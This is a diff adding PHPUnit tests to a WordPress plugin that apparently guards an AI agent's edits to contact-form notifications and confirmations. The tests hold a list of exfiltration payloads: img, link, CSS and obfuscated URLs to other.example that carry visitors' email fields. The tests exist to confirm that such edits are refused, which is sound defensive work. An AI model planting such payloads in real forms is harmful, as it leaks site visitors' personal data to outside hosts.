@@ -5,6 +5,7 @@ namespace RebelCode\SiteSwitchboard\Tests;
 use RebelCode\SiteSwitchboard\Abilities\RawSave;
 use RebelCode\SiteSwitchboard\Admin\Screens\ActivityScreen;
 use RebelCode\SiteSwitchboard\Admin\Screens\Diff;
+use RebelCode\SiteSwitchboard\Packs\Bundled\FormsText;
 use RebelCode\SiteSwitchboard\Packs\Packs;
 use RebelCode\SiteSwitchboard\Safety\Guard;
 use RebelCode\SiteSwitchboard\Safety\Journal;
@@ -890,6 +891,265 @@ class Test_Packs_Forms_Write extends AbilitiesTestCase {
 			$form = $this->whole( $plugin, (int) $change['object_id'] );
 			$this->assertSame( 'gravity-forms' === $plugin ? '1' : 'trash', $form['is_trash'] ?? $form['post_status'] );
 		}
+	}
+
+	/** What a visitor typed in the email field, as the plugin writes it. */
+	private function own_tag( string $plugin ): string {
+		$tags = array(
+			'gravity-forms'  => '{Email:2}',
+			'contact-form-7' => '[your-email]',
+			'wpforms'        => '{field_id="2"}',
+		);
+		return $tags[ $plugin ];
+	}
+
+	/**
+	 * The form with this text as the message of its email and its confirmation.
+	 */
+	private function form_with_messages( string $plugin, string $mail, string $end ): int {
+		$over = array(
+			'gravity-forms'  => array(
+				'notifications' => array( 'n1' => array( 'message' => $mail ) + $this->gravity()['notifications']['n1'] ),
+				'confirmations' => array( 'c1' => array( 'message' => $end ) + $this->gravity()['confirmations']['c1'] ),
+			),
+			'contact-form-7' => array(
+				'mail'     => array( 'body' => $mail ) + $this->cf7()['mail'],
+				'messages' => array( 'mail_sent_ok' => $end ),
+			),
+			'wpforms'        => array(
+				'settings' => array(
+					'notifications' => array( '1' => array( 'message' => $mail ) ),
+					'confirmations' => array( '1' => array( 'message' => $end ) ),
+				),
+			),
+		);
+		return $this->form( $plugin, $over[ $plugin ] );
+	}
+
+	/** What the agent got back, without the numbers that differ with every request. */
+	private function answer( $result ): string {
+		$this->assertWPError( $result );
+		return (string) preg_replace( '/\d+/', '#', wp_json_encode( array( $result->get_error_code(), $result->get_error_messages(), $result->get_error_data() ) ) );
+	}
+
+	/** @dataProvider plugins */
+	public function test_answers_can_not_be_sent_out_through_an_address_in_a_text( string $plugin ): void {
+		$id     = $this->form( $plugin );
+		$before = $this->whole( $plugin, $id );
+		$mail   = array( 'action' => 'notification', 'notification' => $this->id_of( $plugin, 'mail' ) );
+		$end    = array( 'action' => 'confirmation', 'confirmation' => $this->id_of( $plugin, 'end' ) );
+		$field  = '{field:' . $this->id_of( $plugin, 'email' ) . '}';
+		$texts  = array(
+			'<img src="https://other.example/?e=%s">',
+			"<img src='https://other.example/?e=%s' alt=\"\">",
+			'<img alt="x" src=https://other.example/%s>',
+			'<a href="/thanks/%s">a</a>',
+			'<a href="mailto:x@other.example?body=%s">a</a>',
+			'<p title="%s">a</p>',
+			'<p style="background:url(https://other.example/%s)">a</p>',
+			'&lt;img src="https://other.example/?e=%s"&gt;',
+			'<img src="https://other.example/?e=&#123;field:' . $this->id_of( $plugin, 'email' ) . '&#125;%s">',
+			'https://other.example/?e=%s',
+			'https&#58;//other.example/?e=%s',
+			'https://other.example/?e=<b>%s</b>',
+			'https://other.example/<em>x</em>%s',
+			"https://other.example/?e=\u{200B}%s",
+			'//other.example/%s',
+			'www.other.example/%s',
+			'other.example/?e=%s',
+			'https://<b>other</b>.example/<br title="x"/>%s.other.example',
+			'%s.other.example',
+			'%s@other.example',
+			'mailto:%s',
+		);
+		foreach ( $texts as $text ) {
+			foreach ( array( $field, '{all_fields}', $this->own_tag( $plugin ) ) as $tag ) {
+				$full = sprintf( $text, $tag );
+				$this->assertNotSame( array(), FormsText::tagged_places( $full, $tag[0] ), $full );
+				foreach ( array( $mail, $end ) as $change ) {
+					$result = $this->update( $plugin, $id, array( $change + array( 'message' => $full ) ) );
+					$this->assertWPError( $result, $full );
+					$this->assertContains( $result->get_error_code(), array( 'site_switchboard_tag_in_address', 'site_switchboard_unsafe_html', 'site_switchboard_tag_not_allowed' ), $full . ' ' . $result->get_error_message() );
+				}
+			}
+			$new = sprintf( $text, '{field:2}' );
+			foreach ( array( 'notification', 'confirmation' ) as $part ) {
+				$this->assertWPError( $this->create( $plugin, array( $part => array( 'message' => $new ) ) ), $new );
+			}
+		}
+		$this->assertRefused( 'tag_in_address', $this->update( $plugin, $id, array( $mail + array( 'subject' => 'https://other.example/?e=' . $field ) ) ) );
+		$this->assertSame( $before, $this->whole( $plugin, $id ) );
+		$this->assertSame( 0, $this->count_rows( 'approvals' ), 'the owner is not even asked' );
+		$this->assertSame( 0, $this->count_rows( 'changes' ) );
+
+		$this->assertOk( $this->update( $plugin, $id, array( $mail + array( 'message' => "<p>See https://example.org/help</p><p>$field</p>Email: $field, <b>{date}</b>.\nhttps://example.org/ $field" ) ) ) );
+	}
+
+	public function test_a_text_that_could_not_be_checked_is_refused(): void {
+		$this->assertSame( '', FormsText::whole( '' ) );
+		$this->expectExceptionMessage( 'too long or too complex to check' );
+		FormsText::whole( null );
+	}
+
+	/** @dataProvider plugins */
+	public function test_a_tag_the_owner_put_in_an_attribute_stays_in_that_one_only( string $plugin ): void {
+		$own  = $this->own_tag( $plugin );
+		$link = "<a href='https://example.org/u/$own'>you</a>";
+		$id   = $this->form_with_messages( $plugin, 'x', 'Old ' . $link );
+		$end  = array( 'action' => 'confirmation', 'confirmation' => $this->id_of( $plugin, 'end' ) );
+		foreach ( array( "<a href='https://example.org/v/$own'>you</a>", "<img src='https://example.org/u/$own'>", "$link https://example.org/$own" ) as $text ) {
+			$this->assertRefused( 'tag_in_address', $this->update( $plugin, $id, array( $end + array( 'message' => $text ) ) ), $text );
+		}
+		$this->assertOk( $this->update( $plugin, $id, array( $end + array( 'message' => 'New ' . $link ) ) ) );
+	}
+
+	public function test_an_image_may_have_its_attributes_in_any_order(): void {
+		$id  = $this->form( 'gravity-forms' );
+		$end = array( 'action' => 'confirmation', 'confirmation' => 'c1' );
+		$this->assertOk( $this->update( 'gravity-forms', $id, array( $end + array( 'message' => '<img src="https://example.org/a.png" alt="A" width=\'20\' />' ) ) ) );
+		$this->assertRefused( 'unsafe_html', $this->update( 'gravity-forms', $id, array( $end + array( 'message' => '<img src="https://example.org/a.png" onload="x()" alt="A">' ) ) ) );
+	}
+
+	public function test_a_tag_of_the_owner_in_a_label_or_help_text_does_not_move_into_an_address(): void {
+		$over                             = $this->gravity();
+		$over['fields'][0]['label']       = 'For {Email:2}';
+		$over['fields'][0]['description'] = 'For {Email:2}';
+		$over['description']              = 'For {Email:2}';
+		$id                               = $this->form( 'gravity-forms', $over );
+		$link                             = '<a href="https://example.org/{Email:2}">x</a>';
+		foreach ( array( array( 'action' => 'form', 'description' => $link ), array( 'action' => 'change-field', 'field' => '1', 'label' => $link ), array( 'action' => 'change-field', 'field' => '1', 'help' => $link ) ) as $change ) {
+			$this->assertRefused( 'tag_in_address', $this->update( 'gravity-forms', $id, array( $change ) ), wp_json_encode( $change ) );
+		}
+		$this->assertOk( $this->update( 'gravity-forms', $id, array( array( 'action' => 'change-field', 'field' => '1', 'label' => 'Now for {Email:2}' ) ) ) );
+	}
+
+	/** @dataProvider plugins */
+	public function test_a_new_outside_address_in_a_text_asks_and_the_owner_reads_all_of_it( string $plugin ): void {
+		$id    = $this->form_with_messages( $plugin, 'x', 'See https://partner.example/ or <a href="https://example.org/a">us</a>' );
+		$mail  = array( 'action' => 'notification', 'notification' => $this->id_of( $plugin, 'mail' ) );
+		$end   = array( 'action' => 'confirmation', 'confirmation' => $this->id_of( $plugin, 'end' ) );
+		$label = array( 'action' => 'change-field', 'field' => $this->id_of( $plugin, 'name' ) );
+		$texts = array(
+			'<a href="https://other.example/pay?to=1&amp;x=2">pay</a>' => 'https://other.example/pay?to=1&x=2',
+			'<img src="//other.example/p.png">' => '//other.example/p.png',
+			'<a href="/\other.example/x">x</a>' => 'other.example/x',
+			'<a href="mailto:pay@other.example">x</a>' => 'mailto:pay@other.example',
+			'Go to https://other.example/pay?to=1.' => 'https://other.example/pay?to=1',
+			'Go to www.other.example/pay' => 'www.other.example/pay',
+			'Go to other.example' => 'other.example',
+			'Go to https://oth<b>er.exam</b>ple/pay' => 'https://other.example/pay',
+			"Go to pay\u{200B}.other\u{200B}.example" => 'pay.other.example',
+			'https://example.org@other.example/' => 'example.org@other.example',
+			'https://example.org.other.example/' => 'example.org.other.example',
+			'https://partner.example/new' => 'https://partner.example/new',
+		);
+		foreach ( $texts as $text => $address ) {
+			foreach ( array( $mail + array( 'message' => $text ), $end + array( 'message' => $text ) ) as $change ) {
+				$asked = $this->update( $plugin, $id, array( $change ) );
+				$this->assertAsks( $asked, $text );
+				$card = \RebelCode\SiteSwitchboard\Safety\Preview::decode( (string) Guard::get_approval( (int) $asked->get_error_data()['approval_id'] )['preview'] );
+				$list = array_column( $card['lists'], 'items', 'label' )['New outside addresses'] ?? array();
+				$this->assertStringContainsString( $address, implode( ' ', $list ), $text );
+			}
+			$this->assertAsks( $this->create( $plugin, array( 'notification' => array( 'message' => $text ) ) ), $text );
+		}
+		$this->assertAsks( $this->update( $plugin, $id, array( $label + array( 'label' => '<a href="https://other.example/">x</a>' ) ) ) );
+		$this->assertOk( $this->update( $plugin, $id, array( $end + array( 'message' => 'Now see https://partner.example/ or <a href="https://example.org/b">us</a>' ) ) ) );
+	}
+
+	/** @dataProvider plugins */
+	public function test_refusals_quote_stored_text_masked( string $plugin ): void {
+		$over = array(
+			'gravity-forms'  => $this->gravity(),
+			'contact-form-7' => array( 'form' => str_replace( ' Your name', ' Ask jane.doe@example.com', $this->cf7()['form'] ) ),
+			'wpforms'        => array(
+				'fields'   => array( '1' => array( 'label' => 'Ask jane.doe@example.com' ) ),
+				'settings' => array( 'notifications' => array( '1' => array( 'notification_name' => 'To jane.doe@example.com' ) ) ),
+			),
+		);
+		$over['gravity-forms']['fields'][0]['label']        = 'Ask jane.doe@example.com';
+		$over['gravity-forms']['notifications']['n1']['name'] = 'To jane.doe@example.com';
+		$id     = $this->form( $plugin, $over[ $plugin ] );
+		$change = array( 'action' => 'remove-field', 'field' => $this->id_of( $plugin, 'name' ) );
+		foreach ( array( array( $change ), array( array( 'action' => 'form', 'submit_text' => 'x' ), $change ) ) as $changes ) {
+			$result = $this->update( $plugin, $id, $changes );
+			$this->assertRefused( 'field_in_use', $result );
+			$this->assertStringNotContainsString( 'jane.doe', $this->answer( $result ) );
+			$this->assertStringContainsString( 'Ask j***@e***.com', $result->get_error_message() );
+		}
+	}
+
+	/** @dataProvider plugins */
+	public function test_a_guessed_address_gets_the_same_answer_right_or_wrong( string $plugin ): void {
+		$id    = $this->form_with_messages( $plugin, 'Write to owner@example.com', 'Call owner@example.com or see <a href="https://example.org/?k=right">us</a>' );
+		$mail  = array( 'action' => 'notification', 'notification' => $this->id_of( $plugin, 'mail' ) );
+		$end   = array( 'action' => 'confirmation', 'confirmation' => $this->id_of( $plugin, 'end' ) );
+		$reply = array( $mail + array( 'reply_to' => 'owner@example.com' ) );
+		$this->approve( $this->update( $plugin, $id, $reply ) );
+		$this->assertOk( $this->update( $plugin, $id, $reply ) );
+		$before = $this->whole( $plugin, $id );
+		$cases  = array(
+			array( $mail, 'to', array( 'owner@example.com' ), array( 'other@example.com' ) ),
+			array( $mail, 'add_to', array( 'owner@example.com' ), array( 'other@example.com' ) ),
+			array( $mail, 'reply_to', 'owner@example.com', 'other@example.com' ),
+			array( $mail, 'message', 'Write to owner@example.com', 'Write to other@example.com' ),
+			array( $end, 'message', 'Call owner@example.com or see <a href="https://example.org/?k=right">us</a>', 'Call owner@example.com or see <a href="https://example.org/?k=wrong">us</a>' ),
+			array( $end, 'message', 'Call owner@example.com or see <a href="https://example.org/?k=right">us</a>', 'Call other@example.com or see <a href="https://example.org/?k=right">us</a>' ),
+		);
+		foreach ( $cases as list( $change, $key, $right, $wrong ) ) {
+			$asked = $this->update( $plugin, $id, array( $change + array( $key => $right ) ) );
+			$this->assertAsks( $asked, $key );
+			$this->assertSame( $this->answer( $this->update( $plugin, $id, array( $change + array( $key => $wrong ) ) ) ), $this->answer( $asked ), $key );
+			$this->approve( $asked );
+			$this->assertRefused( 'no_change', $this->update( $plugin, $id, array( $change + array( $key => $right ) ) ), 'only now' );
+		}
+		$this->assertSame( $before, $this->whole( $plugin, $id ) );
+	}
+
+	/** @dataProvider plugins */
+	public function test_creating_does_not_tell_the_admin_address( string $plugin ): void {
+		$this->need( $plugin );
+		$right = $this->create( $plugin, array( 'notification' => array( 'to' => array( 'admin@example.com' ), 'reply_to' => 'admin@example.com' ) ) );
+		$wrong = $this->create( $plugin, array( 'notification' => array( 'to' => array( 'alice@example.com' ), 'reply_to' => 'alice@example.com' ) ) );
+		$this->assertAsks( $right );
+		$this->assertSame( $this->answer( $wrong ), $this->answer( $right ) );
+	}
+
+	/** @dataProvider plugins */
+	public function test_a_guessed_redirect_gets_the_same_answer_right_or_wrong( string $plugin ): void {
+		if ( 'contact-form-7' === $plugin ) {
+			$this->assertTrue( true, 'has none' );
+			return;
+		}
+		$id    = $this->form( $plugin );
+		$end   = array( 'action' => 'confirmation', 'confirmation' => $this->id_of( $plugin, 'end' ) );
+		$right = array( $end + array( 'url' => 'https://example.com/thanks?k=right' ) );
+		$this->approve( $this->update( $plugin, $id, $right ) );
+		$this->assertOk( $this->update( $plugin, $id, $right ) );
+		$asked = $this->update( $plugin, $id, $right );
+		$this->assertAsks( $asked );
+		$this->assertSame( $this->answer( $this->update( $plugin, $id, array( $end + array( 'url' => 'https://example.com/thanks?k=wrong' ) ) ) ), $this->answer( $asked ) );
+	}
+
+	public function test_guessed_labels_choices_and_titles_get_the_same_answer_right_or_wrong(): void {
+		$over = $this->gravity();
+
+		$over['title']                          = 'For owner@example.com';
+		$over['fields'][0]['label']             = 'Ask owner@example.com';
+		$over['fields'][2]['choices'][0]['text'] = 'owner@example.com';
+		$id    = $this->form( 'gravity-forms', $over );
+		$field = array( 'action' => 'change-field' );
+		$cases = array(
+			array( $field + array( 'field' => '1' ), 'label', 'Ask owner@example.com', 'Ask other@example.com' ),
+			array( $field + array( 'field' => '3' ), 'choices', array( 'owner@example.com', 'Help' ), array( 'other@example.com', 'Help' ) ),
+			array( array( 'action' => 'form' ), 'title', 'For owner@example.com', 'For other@example.com' ),
+		);
+		foreach ( $cases as list( $change, $key, $right, $wrong ) ) {
+			$answer = $this->answer( $this->update( 'gravity-forms', $id, array( $change + array( $key => $right ) ) ) );
+			$this->assertStringNotContainsString( 'no_change', $answer );
+			$this->assertSame( $this->answer( $this->update( 'gravity-forms', $id, array( $change + array( $key => $wrong ) ) ) ), $answer, $key );
+		}
+		$this->assertSame( $this->answer( $this->create( 'gravity-forms', array( 'title' => 'For other@example.com' ) ) ), $this->answer( $this->create( 'gravity-forms', array( 'title' => 'For owner@example.com' ) ) ) );
 	}
 
 	/** @dataProvider plugins */
